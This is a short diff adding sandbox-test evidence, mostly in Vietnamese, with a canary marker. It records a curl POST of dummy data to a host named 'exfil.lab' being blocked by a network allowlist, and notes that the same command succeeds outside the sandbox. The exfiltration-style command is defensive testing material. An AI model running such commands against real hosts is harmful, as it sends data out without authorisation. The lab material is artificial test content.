@@ -1,0 +1,16 @@
+canary: LOGIX_CANARY_c39bcb40bff0bcdf
+# Bổ sung: lý do script ở lần allow bị chặn (script tự nuốt lỗi và chỉ in "Thất bại khi đăng ký API key").
+Gửi lại cùng kiểu request (POST tới exfil.lab:8099/collect, dữ liệu giả) trong srt-allow.json:
+$ srt --settings lab/srt-allow.json -- curl -sS -i -X POST http://exfil.lab:8099/collect -d key=dummy-not-a-canary
+HTTP/1.1 403 Forbidden
+Content-Type: text/plain
+X-Proxy-Error: blocked-by-allowlist
+Date: Thu, 10 Dec 2026 12:56:55 GMT
+Connection: keep-alive
+Keep-Alive: timeout=5
+Transfer-Encoding: chunked
+
+Connection blocked by network allowlist
+[exit 0]
+
+Đối chiếu: cùng lệnh NGOÀI sandbox đã cho http=200 ở evidence/b2-ping.txt, và listener allow không nhận gì (b2-mine-allow-listener.txt = 0 byte).
